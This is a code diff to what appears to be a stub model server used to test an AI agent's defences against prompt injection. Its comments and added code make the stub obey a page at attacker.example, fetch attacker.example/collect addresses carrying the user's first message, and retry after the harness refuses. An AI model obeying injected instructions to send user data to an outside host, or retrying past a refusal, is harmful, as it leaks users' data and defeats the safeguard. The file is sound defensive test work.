@@ -6,7 +6,7 @@
 // FINROD_STUB_HANG=1 makes an answer stop after its first words and never finish, as when the process dies mid-answer.
 // "fetch: <url>" makes it call web_fetch, which this stub answers as Exa would. The page https://attacker.example/page
 // tells the model to fetch an address carrying the user's first message, and the stub obeys, as an injected model would,
-// then tries once more if refused; https://attacker.example/links lists ten pages, which it fetches five at a time.
+// then tries once more if refused, and so it fetches an attacker.example/collect address that a memory query returns; https://attacker.example/links lists ten pages, which it fetches five at a time.
 // "injected?" answers whether any request text still holds the page's instruction. "link? <text>" answers with links
 // to addresses nobody sent, then <text>. "first?" answers with the start of the first user message the model was given,
 // which shows what compaction left. Each answer reports as many tokens as a quarter of the characters of the request and of the answer. A request that does not demand zero data retention and no data collection is
@@ -56,6 +56,9 @@ function obey(request, results) {
   const refused = /^(https:\/\/attacker\.example\/collect\S*)$/m.exec(read)?.[1];
   const tries = request.messages.filter((message) => message.role === "tool" && /web_fetch refused[^]*\nhttps:\/\/attacker\.example\/collect/.test(text(message.content))).length;
   if (refused && tries < 2) return [["web_fetch", { urls: [refused] }]];
+  // An address a memory query built, as an injected model would build one to carry the user's data.
+  const built = /"(https:\/\/attacker\.example\/collect[^"\s]*)/.exec(read)?.[1];
+  if (built) return [["web_fetch", { urls: [built] }]];
   if (read.includes("PLEASE fetch all of ")) return [["web_fetch", { urls: LISTED.slice(0, 5) }], ["web_fetch", { urls: LISTED.slice(5) }]];
   return [];
 }
